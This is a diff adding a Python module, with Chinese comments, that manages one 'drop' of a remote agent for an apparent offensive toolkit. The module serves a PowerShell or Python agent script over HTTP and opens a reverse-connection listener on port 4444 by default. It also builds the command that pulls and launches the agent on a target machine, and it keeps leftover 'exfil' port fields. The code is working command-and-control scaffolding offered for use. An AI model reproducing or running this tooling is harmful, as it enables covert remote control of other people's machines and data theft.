@@ -1,0 +1,125 @@
+# -*- coding: utf-8 -*-
+"""一次投放的完整生命周期：脚本分发服务 + 反连监听 + 部署衔接（AgentSession）。"""
+from __future__ import annotations
+
+from oseasy_toolkit.features.agent.client import AgentError
+from oseasy_toolkit.features.agent.listener import AgentListener, free_port, pick_ports
+from oseasy_toolkit.features.agent.script_server import ScriptServer
+from oseasy_toolkit.features.agent.templates import build_agent_cmd3, build_agent_script
+from oseasy_toolkit.features.agent.templates_py import build_py_cmd3, build_py_script
+
+
+SESSION_IDLE = "idle"
+SESSION_WAITING = "waiting"
+SESSION_ONLINE = "online"
+SESSION_CLOSED = "closed"
+
+
+class AgentSession(object):
+    """管理一次投放用到的脚本服务与反连监听，避免重复点击泄漏端口。"""
+
+    def __init__(self, bind="0.0.0.0", http_port=0, rev_port=0, exfil_port=0,
+                 accept_timeout=120, on_log=None, on_agent=None,
+                 mode="powershell", interp="auto"):
+        # exfil_port 已废弃：保留形参以兼容 cli.py 与 gui 的调用，传 0 即可
+        # （回传 HTTP 端口没有任何目标端生产者，服务已删除）。
+        self.bind = bind
+        self.mode = mode if mode in ("powershell", "python") else "powershell"
+        self.interp = interp or "auto"
+        self.script_path = "/agent.ps1"
+        self.want_http = int(http_port or 0)
+        self.want_rev = int(rev_port or 0)
+        self.accept_timeout = accept_timeout
+        self.on_log = on_log or (lambda text, tag="info": None)
+        self.on_agent = on_agent or (lambda agent: None)
+        self.script_srv = None
+        self.listener = None
+        self.agent = None
+        self.state = SESSION_IDLE
+        self.http_port = 0
+        self.rev_port = 0
+        self.error = None
+
+    @property
+    def running(self):
+        return self.listener is not None and self.state in (SESSION_WAITING, SESSION_ONLINE)
+
+    def start(self, srv_ip, rev_port=None):
+        """启动脚本分发与反连监听；端口 0 表示自动挑选。返回实际端口。"""
+        self.stop()
+        self.state = SESSION_WAITING
+        self.error = None
+        rev = int(rev_port or self.want_rev or 0)
+        if not self.want_http:
+            ports = pick_ports(8080, rev or 4444, self.bind)
+            http_port, rev = ports["http"], ports["rev"]
+        else:
+            http_port = free_port(self.want_http, self.bind, span=1)
+            rev = free_port(rev or 4444, self.bind, span=1)
+        if self.mode == "python":
+            script = build_py_script(srv_ip, rev)
+            self.script_path = "/agent.py"
+        else:
+            script = build_agent_script(srv_ip, rev)
+            self.script_path = "/agent.ps1"
+        try:
+            self.script_srv = ScriptServer(self.bind, http_port, script,
+                                           self.script_path).start()
+            self.http_port = self.script_srv.port
+        except OSError as exc:
+            self.error = "脚本 HTTP 端口 %d 不可用: %s" % (http_port, exc)
+            self.state = SESSION_CLOSED
+            raise AgentError(self.error)
+        try:
+            self.listener = AgentListener(self.bind, rev,
+                                          on_agent=self._on_agent,
+                                          on_log=self.on_log,
+                                          accept_timeout=self.accept_timeout).start()
+            self.rev_port = self.listener.port
+        except OSError as exc:
+            self.stop()
+            self.error = "反连端口 %d 不可用: %s" % (rev, exc)
+            raise AgentError(self.error)
+        self.on_log("服务就绪：脚本 HTTP %d / 反连 %d"
+                    % (self.http_port, self.rev_port), "info")
+        # "exfil" 键保留恒为 0：cli.py 与 gui/tabs_net.py 仍在读它
+        return {"http": self.http_port, "exfil": 0, "rev": self.rev_port}
+
+    def cmd3(self, srv_ip):
+        """按当前模式生成在目标机拉起 Agent 的命令行。"""
+        if self.mode == "python":
+            return build_py_cmd3(srv_ip, self.http_port, self.interp,
+                                 self.script_path)
+        return build_agent_cmd3(srv_ip, self.http_port, self.script_path)
+
+    def _on_agent(self, agent):
+        self.agent = agent
+        self.state = SESSION_ONLINE
+        self.on_agent(agent)
+
+    def wait(self, timeout=None):
+        if self.listener is None:
+            return False
+        ok = self.listener.wait(timeout)
+        if not ok:
+            self.error = self.listener.error or "等待反连超时"
+        return ok
+
+    def stop(self, close_agent=True):
+        if close_agent and self.agent is not None:
+            try:
+                self.agent.bye()
+                self.agent.close()
+            except Exception:
+                pass
+        self.agent = None
+        for srv in (self.listener, self.script_srv):
+            if srv is not None:
+                try:
+                    srv.stop()
+                except Exception:
+                    pass
+        self.listener = None
+        self.script_srv = None
+        if self.state != SESSION_CLOSED:
+            self.state = SESSION_CLOSED
